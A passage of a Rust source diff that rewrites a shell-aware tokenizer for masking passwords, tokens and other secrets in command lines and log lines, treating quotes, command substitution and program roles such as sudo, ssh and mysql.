@@ -22,6 +22,7 @@ use crate::security::Ctx;
 use crate::sys::preload::Level;
 use crate::sys::proc;
 use crate::sys::proctree::{self, Sample};
+use crate::sys::suspect::{base, takes_code, INTERPRETERS, SHELLS, STARTERS};
 use crate::util::{fmt_bytes, fmt_local, sanitize};
 
 /// Environment variables whose values the file keeps: what a responder reads to tell how the
@@ -116,19 +117,593 @@ const AFTER_SSHPASS: [&str; 4] = ["ssh", "scp", "sftp", "rsync"];
 /// How a statement of SQL starts: after "mysql -e a; select b" the options are still mysql's.
 const SQL: [&str; 12] = ["select", "insert", "update", "delete", "create", "alter", "drop", "grant", "flush", "show", "set", "use"];
 
-/// A walk over a command line, or any line, that leaves the secrets in it out.
-#[derive(Default)]
-struct Mask {
-    /// The options the program named last takes a secret with, until each is met.
-    options: Vec<(&'static str, Takes)>,
-    /// What the next word is.
-    next: Next,
-    /// It is within a statement of SQL about an account: what comes after BY and PASSWORD is a password.
-    account: bool,
+/// What the program of a command does with its arguments, where that decides what a password in one is.
+#[derive(Clone, Copy, Default, PartialEq)]
+enum Role {
+    #[default]
+    Other,
+    /// It hands them to a shell, which splits them once more.
+    Runs,
+    /// It writes them where a shell may read them, and a \n in them as the end of a line.
+    Prints,
+    /// NAME=value in front of the program it starts are variables.
+    Sets,
+    /// NAME=value after its -e, or git's -c, are settings.
+    SetsWithE,
+    /// Its -e, -c or -r takes code in another language than the shell's.
+    Code,
+    /// Its -e takes statements of SQL.
+    Sql,
+    /// A shell; and one with -c, which runs its argument.
+    Shell,
+    ShellWithC,
 }
 
-/// See [`Mask::next`].
-#[derive(Clone, Copy, Default)]
+impl Role {
+    fn of(name: &str) -> Role {
+        match name.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.') {
+            "ssh" | "autossh" | "mosh" | "pssh" | "pdsh" | "clush" | "eval" | "watch" | "parallel" | "tmux" | "screen" | "trap" | "sg" => Role::Runs,
+            "echo" | "printf" => Role::Prints,
+            "env" | "sudo" | "export" | "declare" | "typeset" | "local" | "readonly" => Role::Sets,
+            "docker" | "podman" | "nerdctl" | "ansible-playbook" | "git" => Role::SetsWithE,
+            "mysql" | "mariadb" => Role::Sql,
+            n if SHELLS.contains(&n) => Role::Shell,
+            n if INTERPRETERS.contains(&n) => Role::Code,
+            _ => Role::Other,
+        }
+    }
+}
+
+/// Who reads a text, as far as its quotes differ.
+#[derive(Clone, Copy, Default, PartialEq)]
+enum Language {
+    /// A shell (POSIX.1-2024, Shell Command Language, 2.2): between ' and ' a backslash means nothing.
+    #[default]
+    Shell,
+    /// bash, zsh or ksh: one that certainly has $'...' too.
+    Bash,
+    /// fish: there it escapes the next character.
+    Fish,
+    /// A database: so it does here, and $( ) means nothing.
+    Sql,
+    /// An interpreter's code: as with SQL. Only a string is a password in it, anything else is worked out.
+    Code,
+}
+
+/// A text, and for each byte where it stands in the line that is masked: a text can be what the quotes of
+/// another one hold, put together from pieces of it.
+#[derive(Clone, Copy)]
+struct Text<'a> {
+    s: &'a str,
+    at: &'a [(u32, u32)],
+}
+
+/// A word as the program gets it, without its quotes; or a part of one.
+#[derive(Clone, Copy)]
+struct Word<'a> {
+    s: &'a str,
+    at: &'a [(u32, u32)],
+    /// For each byte which of `quotes` it stands in, from 1 on, and 0 for none; empty when there are none.
+    within: &'a [u32],
+    /// Where the quotes of the word stand in the line, from the first one to behind the second.
+    quotes: &'a [(u32, u32)],
+    /// Where the word stands in the line, with its quotes.
+    from: u32,
+    to: u32,
+    /// What a command prints is glued to its end.
+    open: bool,
+}
+
+impl<'a> Word<'a> {
+    fn within(&self, i: usize) -> u32 {
+        self.within.get(i).copied().unwrap_or(0)
+    }
+
+    /// Whether one pair of quotes holds all of it from `i` on.
+    fn is_one(&self, i: usize) -> bool {
+        let q = self.within(i);
+        q != 0 && self.within[i..].iter().all(|w| *w == q)
+    }
+
+    fn part(&self, from: usize, to: usize) -> Word<'a> {
+        let last = to == self.s.len();
+        let quote = |i: usize, beside: usize| (self.within(i) != self.within(beside)).then(|| self.within(i)).filter(|q| *q != 0).map(|q| self.quotes[q as usize - 1]);
+        let start = match from {
+            0 => self.from,
+            _ if from == self.s.len() => self.to,
+            _ => quote(from, from - 1).map_or(self.at[from].0, |q| q.0),
+        };
+        let end = match to {
+            _ if last => self.to,
+            _ if to == from => start,
+            _ => quote(to - 1, to).map_or(self.at[to - 1].1, |q| q.1),
+        };
+        Word { s: &self.s[from..to], at: &self.at[from..to], within: if self.within.is_empty() { &[] } else { &self.within[from..to] }, quotes: self.quotes, from: start, to: end, open: self.open && last }
+    }
+
+    /// Where a value in a list that starts at `from` ends: at the next , or & of the list itself, or at the end.
+    /// And where that is.
+    fn value_in_list(&self, from: usize, own: &dyn Fn(usize) -> bool) -> (usize, usize) {
+        let after = (from..self.s.len()).find(|i| matches!(self.s.as_bytes()[*i], b',' | b'&') && own(*i)).unwrap_or(self.s.len());
+        (self.inner(from, after, own), after)
+    }
+
+    /// Where a value ends that is followed by brackets and quotes up to `to`: those that close something around it
+    /// aren't part of it.
+    fn inner(&self, from: usize, to: usize, own: &dyn Fn(usize) -> bool) -> usize {
+        let b = self.s.as_bytes();
+        let mut end = to;
+        while end > from && own(end - 1) && b")]}`\"',".contains(&b[end - 1]) {
+            end -= 1;
+        }
+        // (a quote that it starts with, where quotes are characters like any other)
+        end + usize::from(end > from && end < to && matches!(b[from], b'"' | b'\'') && b[from] == b[end])
+    }
+}
+
+/// A word in quotes or with escapes: see [`Word`].
+#[derive(Default)]
+struct Quoted {
+    s: String,
+    at: Vec<(u32, u32)>,
+    within: Vec<u32>,
+    quotes: Vec<(u32, u32)>,
+    /// What stands in $( ) and between two ` in it, which the shell runs before it is a word: only the marks
+    /// around it are in `s`.
+    commands: Vec<Quoted>,
+}
+
+impl Quoted {
+    /// Add these bytes of a text, as they are.
+    fn add(&mut self, t: Text, from: usize, to: usize, quote: u32) {
+        self.s.push_str(&t.s[from..to]);
+        self.at.extend(&t.at[from..to]);
+        self.within.resize(self.s.len(), quote);
+    }
+
+    /// Add what these bytes stand for, a backslash and what it escapes.
+    fn escaped(&mut self, t: Text, from: usize, to: usize, quote: u32, c: &str) {
+        self.s.push_str(c);
+        self.at.resize(self.s.len(), (t.at[from].0, t.at[to - 1].1));
+        self.within.resize(self.s.len(), quote);
+    }
+
+    /// Add these bytes up to a command, and its marks.
+    fn command(&mut self, t: Text, from: usize, start: usize, to: usize, quote: u32, its: Quoted) {
+        self.add(t, from, start, quote);
+        self.escaped(t, start, to, quote, if t.s.as_bytes()[start] == b'$' { "$()" } else { "``" });
+        self.commands.push(its);
+    }
+
+    /// Add these bytes, and for each backslash and the byte behind it what they are to `means`, if that is
+    /// something else.
+    fn unescaped(&mut self, t: Text, from: usize, to: usize, quote: u32, means: fn(u8) -> Option<&'static str>) {
+        let b = t.s.as_bytes();
+        let (mut i, mut done) = (from, from);
+        while i < to {
+            if b[i] == b'\\' && i + 1 < to {
+                if b[i + 1].is_ascii() && let Some(c) = means(b[i + 1]) {
+                    self.add(t, done, i, quote);
+                    self.escaped(t, i, i + 2, quote, c);
+                    done = i + 2;
+                }
+                i += 1;
+            }
+            i += 1;
+        }
+        self.add(t, done, to, quote);
+    }
+}
+
+/// What a backslash and this character are between two backticks, and between " and ".
+fn in_backticks(c: u8) -> Option<&'static str> {
+    if c == b'"' { None } else { in_double(c) }
+}
+
+fn in_double(c: u8) -> Option<&'static str> {
+    Some(match c {
+        b'\\' => "\\",
+        b'`' => "`",
+        b'$' => "$",
+        b'"' => "\"",
+        _ => return None,
+    })
+}
+
+/// What they are in the strings of SQL and of the programs' languages.
+fn in_string(c: u8) -> Option<&'static str> {
+    Some(match c {
+        b'\\' => "\\",
+        b'\'' => "'",
+        b'"' => "\"",
+        _ => return None,
+    })
+}
+
+/// What they are in $'...' and to printf and echo: a letter or a digit can be any character, the end of a line too.
+fn printed(c: u8) -> Option<&'static str> {
+    if c.is_ascii_alphanumeric() { Some("\n") } else { in_string(c) }
+}
+
+/// What a text is made of.
+enum Token {
+    /// A word: from where to where in the text, whether what a command prints is glued to it, and without its
+    /// quotes, if it has any.
+    Word(usize, usize, bool, Option<Box<Quoted>>),
+    /// The command between two backticks.
+    Command(Box<Quoted>),
+    /// The end of a command, where another one may start: ; for all that ends one for good, | for a pipe, & for
+    /// one between two words, as in an address, $ for the start of $( ), and ( and ).
+    End(u8),
+    /// < or > and the like: a file follows.
+    Redirect,
+}
+
+impl Token {
+    fn word<'a>(&'a self, t: Text<'a>) -> Option<Word<'a>> {
+        let Token::Word(from, to, open, quoted) = self else { return None };
+        // (an argument can be empty)
+        let at = |i: usize| t.at.get(i).map_or(t.s.len() as u32, |a| a.0);
+        let end = if from < to { t.at[*to - 1].1 } else { at(*from) };
+        let w = Word { s: &t.s[*from..*to], at: &t.at[*from..*to], within: &[], quotes: &[], from: at(*from), to: end, open: *open };
+        Some(quoted.as_ref().map_or(w, |q| Word { s: &q.s, at: &q.at, within: &q.within, quotes: &q.quotes, ..w }))
+    }
+}
+
+/// The reading of a text, once and from its start to its end.
+struct Reader<'a> {
+    t: Text<'a>,
+    b: &'a [u8],
+    language: Language,
+    /// Up to here a quote is a character like any other: it stands in a comment, or it can't be told for certain
+    /// which quotes belong together. Then every blank and every backslash ends a word, so that nothing is taken for a
+    /// part of a password.
+    plain: usize,
+    /// Whether a ', a " or a ` can still have a second one.
+    second: [bool; 3],
+    /// Where the last line starts, or may start.
+    last_line: usize,
+}
+
+/// What stands for a control character ([`sanitize`]), and can have been the end of a line.
+const REPLACED: &[u8] = "\u{FFFD}".as_bytes();
+
+fn blank(b: u8) -> bool {
+    matches!(b, b' ' | b'\t' | b'\r' | 0x0b | 0x0c)
+}
+
+/// The words of a text and what is between them. `plain`: its quotes are characters like any other.
+fn read(t: Text, language: Language, plain: bool) -> Vec<Token> {
+    let b = t.s.as_bytes();
+    let mut r = Reader { t, b, language, plain: if plain { b.len() } else { 0 }, second: [true; 3], last_line: b.iter().rposition(|b| matches!(b, b'\n' | 0xef)).unwrap_or(0) };
+    let (mut out, mut i) = (Vec::with_capacity(b.len() / 6 + 1), 0);
+    while i < b.len() {
+        if blank(b[i]) {
+            i += 1;
+            continue;
+        }
+        let (token, to) = r.mark(i).unwrap_or_else(|| r.word(i));
+        out.push(token);
+        i = to;
+    }
+    out
+}
+
+impl Reader<'_> {
+    fn is(&self, i: usize, c: u8) -> bool {
+        self.b.get(i) == Some(&c)
+    }
+
+    fn blank_at(&self, i: usize) -> bool {
+        self.b.get(i).is_none_or(|b| blank(*b) || *b == b'\n')
+    }
+
+    /// Whether a word ends here.
+    fn ends(&self, i: usize) -> bool {
+        match self.b[i] {
+            b';' | b'|' | b'&' | b'(' | b')' | b'<' | b'>' | b'\n' | b'`' => true,
+            b'$' => self.is(i + 1, b'('),
+            0xef => self.b[i..].starts_with(REPLACED),
+            // (in a string with escapes it can stand for the end of a line)
+            b'\\' => i < self.plain,
+            b => blank(b),
+        }
+    }
+
+    /// Whether what stands here within a word is a < or > of its own, as in "a" => "b" or password=a>b, which is no
+    /// shell's: there the name of a file follows, and that has a path here.
+    fn is_angle(&self, i: usize) -> bool {
+        match self.b[i] {
+            b'>' if self.is(i - 1, b'=') => true,
+            b'<' | b'>' => self.b.get(i + 1).is_some_and(u8::is_ascii_alphanumeric),
+            _ => false,
+        }
+    }
+
+    /// What stands here between two words, and where it ends.
+    fn mark(&mut self, i: usize) -> Option<(Token, usize)> {
+        let end = |c: u8, n: usize| Some((Token::End(c), i + n));
+        match self.b[i] {
+            b'\n' | b';' => end(b';', 1),
+            0xef if self.ends(i) => end(b';', REPLACED.len()),
+            b'\\' if self.ends(i) => end(b'&', 1),
+            c @ (b'(' | b')') => end(c, 1),
+            b'$' if self.ends(i) => end(b'$', 2),
+            b'|' if self.is(i + 1, b'|') => end(b';', 2),
+            b'|' => end(b'|', 1 + usize::from(self.is(i + 1, b'&'))),
+            b'&' if self.is(i + 1, b'&') => end(b';', 2),
+            b'&' if self.is(i + 1, b'>') => Some((Token::Redirect, i + 2 + usize::from(self.is(i + 2, b'>')))),
+            b'&' => end(if i == 0 || self.blank_at(i - 1) || self.blank_at(i + 1) { b';' } else { b'&' }, 1),
+            b'<' | b'>' => {
+                let n = self.b[i..].iter().take_while(|b| matches!(b, b'<' | b'>')).count();
+                if n == 2 && self.is(i, b'<') && i >= self.plain {
+                    // the text that follows a << has quotes that are none
+                    self.plain = self.b.len();
+                }
+                Some((Token::Redirect, i + n + usize::from(self.is(i + n, b'&') || self.is(i + n, b'|'))))
+            }
+            b'`' => match self.backtick(i) {
+                Some(to) => {
+                    let mut q = Quoted::default();
+                    q.unescaped(self.t, i + 1, to - 1, 0, in_backticks);
+                    Some((Token::Command(Box::new(q)), to))
+                }
+                None => end(b';', 1),
+            },
+            _ => None,
+        }
+    }
+
+    /// Where the command that starts with the backtick at `i` ends, behind the next one without a backslash.
+    fn backtick(&mut self, i: usize) -> Option<usize> {
+        if i < self.plain || !self.second[2] {
+            return None;
+        }
+        let to = self.next(i + 1, b'`', true);
+        self.second[2] = to.is_some();
+        to
+    }
+
+    /// The place behind the next `c`; where `escapes`, not one with a backslash in front of it.
+    fn next(&self, from: usize, c: u8, escapes: bool) -> Option<usize> {
+        let mut i = from;
+        while let Some(b) = self.b.get(i) {
+            if *b == c {
+                return Some(i + 1);
+            }
+            i += if escapes && *b == b'\\' { 2 } else { 1 };
+        }
+        None
+    }
+
+    /// The word that starts here, and where it ends.
+    fn word(&mut self, from: usize) -> (Token, usize) {
+        if self.is(from, b'#') && from >= self.plain && from < self.last_line {
+            // a comment, up to the end of its line
+            self.plain = self.b[from..].iter().position(|b| *b == b'\n').map_or(self.b.len(), |n| from + n);
+        }
+        let (mut i, mut done) = (from, from);
+        let mut q: Option<Box<Quoted>> = None;
+        while i < self.b.len() && (!self.ends(i) || i > from && self.is_angle(i)) {
+            if matches!(self.b[i], b'\\' | b'\'' | b'"') && i >= self.plain {
+                let word = q.get_or_insert_default();
+                // (the $ of $'...' and $"..." belongs to the quotes)
+                let dollar = self.b[i] != b'\\' && matches!(self.language, Language::Shell | Language::Bash) && self.dollar(done, i);
+                let start = i - usize::from(dollar);
+                word.add(self.t, done, start, 0);
+                done = start;
+                if let Some(to) = self.quotes(i, dollar, word) {
+                    let at = &self.t.at;
+                    word.quotes.push((at[start].0, at[to - 1].1));
+                    (i, done) = (to, to);
+                    continue;
+                }
+            }
+            i += 1;
+        }
+        if let Some(word) = &mut q {
+            word.add(self.t, done, i, 0);
+        }
+        let open = i < self.b.len() && matches!(self.b[i], b'$' | b'`');
+        (Token::Word(from, i, open, q), i)
+    }
+
+    /// What stands in the quotes that open at `i`, or behind the backslash there, added to `word`, and where that
+    /// ends. None where nothing ends it: then it is a character like any other. `dollar`: see [`Reader::single`].
+    fn quotes(&mut self, i: usize, dollar: bool, word: &mut Quoted) -> Option<usize> {
+        let id = word.quotes.len() as u32 + 1;
+        match self.b[i] {
+            b'\\' => {
+                let c = self.t.s[i + 1..].chars().next()?;
+                let to = i + 1 + c.len_utf8();
+                // (behind it the end of a line is none)
+                if !matches!(c, '\n' | '\u{FFFD}') {
+                    word.escaped(self.t, i, to, id, &self.t.s[i + 1..to]);
+                }
+                Some(to)
+            }
+            b'\'' => {
+                let end = if self.second[0] { self.single(i, dollar) } else { Ok(None) };
+                if end.is_err() || dollar && end == Ok(None) {
+                    self.plain = self.b.len();
+                }
+                self.second[0] &= end != Ok(None);
+                let to = end.ok()??;
+                match (self.language, dollar) {
+                    // (to a plain sh it isn't escaped: what stands there may end a word)
+                    (Language::Shell, true) => word.unescaped(self.t, i + 1, to - 1, id, |_| Some("\n")),
+                    (Language::Bash, true) => word.unescaped(self.t, i + 1, to - 1, id, printed),
+                    (Language::Shell | Language::Bash, false) => word.add(self.t, i + 1, to - 1, id),
+                    _ => word.unescaped(self.t, i + 1, to - 1, id, in_string),
+                }
+                Some(to)
+            }
+            _ if matches!(self.language, Language::Sql | Language::Code) => {
+                let to = if self.second[1] { self.next(i + 1, b'"', true) } else { None };
+                self.second[1] &= to.is_some();
+                word.unescaped(self.t, i + 1, to? - 1, id, in_string);
+                to
+            }
+            _ => self.double(i, id, word),
+        }
+    }
+
+    /// Where a ' that opens at `i` is closed. `dollar`: a $ stands before it, and in $'...' of bash a backslash does
+    /// escape, where a plain sh has a $ and a string. Err: this may be either shell, and it makes a difference.
+    fn single(&self, i: usize, dollar: bool) -> Result<Option<usize>, ()> {
+        let to = self.next(i + 1, b'\'', dollar || !matches!(self.language, Language::Shell | Language::Bash));
+        if dollar && self.language == Language::Shell && self.next(i + 1, b'\'', false) != to { Err(()) } else { Ok(to) }
+    }
+
+    /// Whether the character in front of `i` is a $ that says something about the next one ($$ is a number).
+    fn dollar(&self, from: usize, i: usize) -> bool {
+        self.b[from..i].iter().rev().take_while(|b| **b == b'$').count() % 2 == 1
+    }
+
+    /// [`Reader::quotes`] for the " of a shell: the commands within it have quotes of their own.
+    fn double(&mut self, i: usize, id: u32, word: &mut Quoted) -> Option<usize> {
+        if !self.second[1] {
+            return None;
+        }
+        let was = (word.s.len(), word.commands.len());
+        // the brackets and quotes open within it, the innermost last; where the command starts that it is in
+        let (mut open, mut command): (Vec<u8>, _) = (Vec::new(), None);
+        // up to where it is added to the word; behind the last thing that isn't a character of its own
+        let (mut j, mut done, mut last) = (i + 1, i + 1, i + 1);
+        let end = loop {
+            let Some(&c) = self.b.get(j) else { break Ok(None) };
+            let within = open.last().copied().unwrap_or(b'"');
+            let from = j;
+            j += match (within, c) {
+                (_, b'\\') => {
+                    if open.is_empty() && let Some(c) = self.b.get(j + 1).and_then(|c| in_double(*c)) {
+                        word.add(self.t, done, j, id);
+                        word.escaped(self.t, j, j + 2, id, c);
+                        done = j + 2;
+                    }
+                    2
+                }
+                (b'"', b'"') if open.is_empty() => {
+                    word.add(self.t, done, j, id);
+                    break Ok(Some(j + 1));
+                }
+                (b'"', b'"') | (b'(', b')') | (b'{', b'}') => {
+                    open.pop();
+                    if let Some((from, _)) = command.filter(|(_, d)| *d == open.len()) {
+                        let mut its = Quoted::default();
+                        its.add(self.t, from + 2, j, 0);
+                        word.command(self.t, done, from, j + 1, id, its);
+                        (command, done) = (None, j + 1);
+                    }
+                    1
+                }
+                (_, b'"') | (b'(', b'(') => {
+                    open.push(c);
+                    1
+                }
+                (_, b'$') if self.is(j + 1, b'(') || self.is(j + 1, b'{') => {
+                    if self.is(j + 1, b'(') && command.is_none() {
+                        command = Some((j, open.len()));
+                    }
+                    open.push(self.b[j + 1]);
+                    2
+                }
+                (_, b'`') => {
+                    let Some(to) = self.next(j + 1, b'`', true) else { break Ok(None) };
+                    if command.is_none() {
+                        let mut its = Quoted::default();
+                        its.unescaped(self.t, j + 1, to - 1, 0, in_double);
+                        word.command(self.t, done, j, to, id, its);
+                        done = to;
+                    }
+                    to - j
+                }
+                (b'(', b'\'') => match self.single(j, self.dollar(last, j)) {
+                    Ok(Some(to)) => to - j,
+                    Ok(None) => break Ok(None),
+                    Err(()) => break Err(()),
+                },
+                // where a pattern, a comment or the text behind a << stands, brackets and quotes can be none
+                (b'{', b'\'') | (b'(', b'#' | b'<' | b'c') if self.in_doubt(j) => break Err(()),
+                _ => 1,
+            };
+            if j > from + 1 {
+                last = j;
+            }
+        };
+        match end {
+            Ok(Some(to)) => return Some(to),
+            // no other one is closed either
+            Ok(None) => self.second[1] = false,
+            Err(()) => self.plain = self.b.len(),
+        }
+        word.s.truncate(was.0);
+        word.at.truncate(was.0);
+        word.within.truncate(was.0);
+        word.commands.truncate(was.1);
+        None
+    }
+
+    /// Whether what stands here, in a command within quotes, makes it uncertain where those end.
+    fn in_doubt(&self, j: usize) -> bool {
+        let starts = self.blank_at(j - 1) || b"(;|&`".contains(&self.b[j - 1]);
+        match self.b[j] {
+            b'#' => starts,
+            b'<' => self.is(j + 1, b'<') && !self.is(j + 2, b'<') && !self.is(j - 1, b'<'),
+            b'c' => starts && self.b[j..].starts_with(b"case") && self.blank_at(j + 4),
+            _ => true,
+        }
+    }
+}
+
+/// How long the name, the number or the like at the start of `s` is: to a space, a quote, a bracket, or what
+/// separates commands and the parts of a list or an address; with the = after a name.
+fn token(s: &str) -> usize {
+    let ends = |b: &u8| matches!(b, b'=' | b' ' | b'\t'..=b'\r' | b';' | b'|' | b'(' | b')' | b'`' | b'\'' | b'"' | b'{' | b'}' | b'[' | b']' | b'<' | b'>' | b',' | b'?' | b'&');
+    s.bytes().position(|b| ends(&b)).map_or(s.len(), |i| i + usize::from(s.as_bytes()[i] == b'='))
+}
+
+/// How long the mark between a name and its value is that `s` starts with, as in "name": "value".
+fn joins(s: &str) -> Option<usize> {
+    [":", "=>", "="].iter().find(|m| s.starts_with(**m)).map(|m| m.len()).filter(|_| !s.starts_with("=="))
+}
+
+/// Where a shell would split this, or run some of it, if it got to read it.
+fn split(s: &str) -> Option<usize> {
+    s.bytes().position(|b| blank(b) || matches!(b, b'\n' | b';' | b'|' | b'&' | b'(' | b')' | b'<' | b'>' | b'`' | b'\'' | b'"' | b'\\' | 0xef))
+}
+
+/// Whether what follows this option or setting is a command, or code: sh -c, perl -e, --rsh, ProxyCommand=.
+fn runs(option: &str) -> bool {
+    let o = option.to_ascii_lowercase();
+    // (among others too: bash -lc, perl -we)
+    let short = option.starts_with('-') && !option.starts_with("--") && option.len() < 6;
+    short && (option.contains(['c', 'e', 'E']) || matches!(option, "-r" | "-S" | "-x")) || ["command", "cmd", "exec", "eval", "shell", "rsh", "script", "program", "hook"].iter().any(|w| o.contains(w))
+}
+
+/// Whether some of this is done by whoever reads it, and so worth seeing: the value is none that is left out.
+fn does(s: &str) -> bool {
+    s.contains("$(") || s.contains('`')
+}
+
+/// Whether a string in code could be code itself, where its quotes were taken the wrong way round.
+fn like_code(s: &str) -> bool {
+    s.contains([';', '(', ')', '{', '}', '[', ']', '\n']) || s.contains("%x") || s.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| matches!(w, "qx" | "system" | "exec"))
+}
+
+/// Whether the value that starts at `v` of the word, behind this name and a =, is a secret. (PWD=/srv is a
+/// directory, and $password=... is code, in which only a string is one.)
+fn holds_secret(name: &str, w: &Word, v: usize) -> bool {
+    secret_name(name) && !(name.eq_ignore_ascii_case("pwd") && w.s[v..].starts_with('/')) && (!name.starts_with(['$', '@']) || w.within(v) != 0 || w.s[v..].starts_with(['\'', '"']))
+}
+
+/// How a value of an Authorization header starts, with the token as the next word.
+fn is_scheme(s: &str) -> bool {
+    ["bearer", "basic", "digest", "token"].iter().any(|k| s.eq_ignore_ascii_case(k))
+}
+
+/// What the next word is.
+#[derive(Clone, Copy, Default, PartialEq)]
 enum Next {
     #[default]
     Plain,
@@ -136,383 +711,688 @@ enum Next {
     Secret,
     /// A name, this character, and a password.
     Login(char),
-    /// The value of an Authorization header: a scheme and what goes with it.
-    Header,
+    /// The value of an Authorization header: a scheme and what goes with it; where the scheme stands, if it
+    /// was the word before.
+    Header(Option<u32>),
+    /// The value of a name in quotes, as in JSON: up to the end of its quotes, or to the next comma.
+    Listed,
+}
+
+/// What is known of the command that a word belongs to.
+#[derive(Clone, Copy, Default)]
+struct Command {
+    /// Which of [`SECRET_OPTIONS`] the program named last has, one bit for each.
+    options: u32,
+    role: Role,
+    next: Next,
+    /// It is a statement of SQL about an account: what comes after BY and PASSWORD is a password.
+    account: bool,
+}
+
+/// How much of a line is read at once: anybody can write a message of many megabytes into the journal, and the words
+/// of one take more room than the line. What a history gives and a process's arguments are shorter than this.
+const PART: usize = 256 << 10;
+
+/// How many quotes within quotes are read as such: deeper ones are characters like any other.
+const DEPTH: usize = 8;
+
+/// A walk over a command line, or any line, that finds the secrets in it: each word is read once for each pair of
+/// quotes around it, and nothing is looked at again from another place, so that the time goes with the length. What
+/// a shell or an interpreter would run is never part of a secret: where that isn't certain, it is shown.
+#[derive(Default)]
+struct Mask {
+    /// What is shown for which part of the line.
+    cuts: Vec<(u32, u32, &'static str)>,
+    now: Command,
+    language: Language,
+    /// It can't be told for certain which quotes are some: a value ends where one without quotes does.
+    doubt: bool,
 }
 
 impl Mask {
-    /// One argument of a program. A secret in it goes on to its end, whatever is in it, but in a `command` for
-    /// a shell (after -c) it ends with its word.
-    fn argument(&mut self, a: &str, command: bool) -> String {
-        let (options, account) = (self.options.clone(), self.account);
-        let s = self.text(a, !command);
-        // the words in it say nothing about the arguments after it
-        if a.is_empty() || a.contains(char::is_whitespace) {
-            (self.options, self.next) = (options, Next::Plain);
+    /// The line without what was found in it.
+    fn shown(&mut self, line: &str) -> String {
+        self.cuts.sort_unstable_by_key(|c| c.0);
+        let (mut out, mut at) = (String::with_capacity(line.len()), 0);
+        for (from, to, text) in &self.cuts {
+            out.push_str(&line[at..(*from as usize).max(at)]);
+            out.push_str(text);
+            at = at.max(*to as usize);
         }
-        self.account = account;
-        s
+        out + &line[at..]
     }
 
-    /// The text without its secrets. `whole`: it is one argument, not a line of several words, so that a secret
-    /// right at its start goes on to its end.
-    fn text(&mut self, s: &str, mut whole: bool) -> String {
-        let mut out = String::with_capacity(s.len());
-        // how far it is read, whether a word starts there, and whether the first of a command does
-        let (mut at, mut starts, mut first) = (0, true, !whole);
-        // the word before; whether the value of an option stands right behind it
-        let (mut before, mut glued) = ("", false);
-        while let Some(c) = s[at..].chars().next() {
-            let rest = &s[at..];
-            if starts && !matches!(self.next, Next::Plain) && (whole || !c.is_whitespace()) {
-                let next = std::mem::take(&mut self.next);
-                // (an option after --password: the program asks for it)
-                let asks = rest.starts_with('-') && !glued && !matches!(next, Next::Header);
-                glued = false;
-                if !asks && let Some((n, shown)) = self.value(rest, next, whole) {
-                    out.push_str(&shown);
-                    at += n;
-                    (starts, first, whole) = (false, false, false);
-                    continue;
+    /// The secrets of a text of its own, `depth` quotes deep. `now`: what is known of the command it starts with. What
+    /// is known of its last one comes back.
+    fn text(&mut self, t: Text, language: Language, depth: usize, now: Command) -> Command {
+        let tokens = read(t, language, depth >= DEPTH);
+        let was = (self.now, self.language);
+        (self.now, self.language) = (now, language);
+        self.walk(t, &tokens, depth, false);
+        self.language = was.1;
+        std::mem::replace(&mut self.now, was.0)
+    }
+
+    /// The words of a text one by one. `args`: they are a program's arguments, not a line.
+    fn walk(&mut self, t: Text, tokens: &[Token], depth: usize, args: bool) {
+        let word = |i: usize| tokens.get(i).and_then(|x| x.word(t));
+        // the commands around the brackets it is in; the word before; whether a command starts, and whether the
+        // name of a file comes, behind < or >
+        let (mut around, mut before, mut first, mut file) = (Vec::new(), "", !args, false);
+        // the first word alone is what the shell gets that is one more on the way
+        let mut given = std::mem::take(&mut self.now.role);
+        // up to where a value was looked for in vain that goes on to the end of its command
+        let (mut i, mut tried) = (0, 0);
+        // what a word has in $( ) within its quotes is run by the shell that reads this
+        for c in tokens.iter().filter_map(|x| if let Token::Word(.., Some(q)) = x { Some(&q.commands) } else { None }).flatten() {
+            self.text(Text { s: &c.s, at: &c.at }, self.language, depth + 1, Command::default());
+        }
+        while let Some(it) = tokens.get(i) {
+            i += 1;
+            let Some(w) = word(i - 1) else {
+                before = "";
+                match it {
+                    Token::Command(q) => {
+                        let language = if matches!(self.language, Language::Bash | Language::Fish) { self.language } else { Language::Shell };
+                        let its = self.text(Text { s: &q.s, at: &q.at }, language, depth + 1, Command::default());
+                        // `which mysql` -pPASSWORD
+                        if first {
+                            self.now = its;
+                        }
+                        first = false;
+                    }
+                    Token::End(b'(' | b'$') => {
+                        around.push((self.now, first));
+                        (self.now, first) = (Command::default(), true);
+                    }
+                    Token::End(b')') => {
+                        let was = around.pop();
+                        first = was.is_none();
+                        if let Some((now, false)) = was {
+                            self.now = now;
+                        }
+                    }
+                    Token::End(b'&') | Token::Redirect => {}
+                    _ => (self.now.account, first) = (false, true),
                 }
-            }
-            // the end of a word or of a command, or a command within one
-            let ends = matches!(c, ';' | '|') || c == '&' && rest[1..].starts_with(['&', ' ']);
-            let opens = matches!(c, '(' | '`');
-            if ends || opens || c.is_whitespace() {
-                if ends || opens {
-                    // (select count(*) is within one of mysql's)
-                    first |= ends || self.options.is_empty();
-                    before = "";
-                    (self.next, self.account) = (Next::Plain, false);
-                }
-                (starts, whole) = (true, false);
-                out.push(c);
-                at += c.len_utf8();
+                self.now.next = Next::Plain;
+                file = matches!(it, Token::Redirect);
+                continue;
+            };
+            if std::mem::take(&mut file) {
+                // (it announces nothing: in `<<<--password id` it is id that runs)
+                self.argument(&w, "", args, false, depth);
+                self.now.next = Next::Plain;
                 continue;
             }
-            // what is in quotes is an argument, or a name in front of its value
-            if let Some((q, inner)) = quoted(rest) {
-                let n = inner.len() + 2 * q.len();
-                if (secret_name(inner) || is_authorization(inner))
-                    && let Some(gap) = to_value(&rest[n..], &[":", "=>", "="])
-                    && let Some((k, shown)) = listed_value(&rest[n + gap..])
-                {
-                    out.push_str(&rest[..n + gap]);
-                    out.push_str(shown);
-                    at += n + gap + k;
+            let after = word(i).filter(|_| !args);
+            let next = std::mem::take(&mut self.now.next);
+            if self.value(&w, next, args || w.within(0) == 0, depth) {
+                (before, first) = ("", false);
+                continue;
+            }
+            if first && !SQL.iter().any(|s| w.s.eq_ignore_ascii_case(s)) {
+                self.now = Command { account: self.now.account, ..Default::default() };
+            }
+            // what is handed to a program that reads a password: echo x | sudo -S id
+            if first && !self.doubt && matches!(w.s, "echo" | "printf") && let Some(end) = fed(t, tokens, i) {
+                if let (Some(a), Some(b)) = (word(i), word(end - 1)) {
+                    self.cuts.push((a.from, b.to, LEFT_OUT));
+                }
+                (i, first) = (end, false);
+                continue;
+            }
+            // (PASSWORD('x') in SQL)
